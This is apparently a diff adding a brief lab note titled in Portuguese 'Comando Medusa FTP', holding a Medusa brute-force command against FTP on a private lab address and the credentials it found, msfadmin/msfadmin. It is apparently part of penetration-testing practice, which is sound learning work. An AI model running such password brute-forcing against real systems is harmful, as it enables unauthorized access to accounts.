@@ -1,0 +1,6 @@
+Comando Medusa FTP
+
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
+
+msfadmin
+msfadmin SUCESS
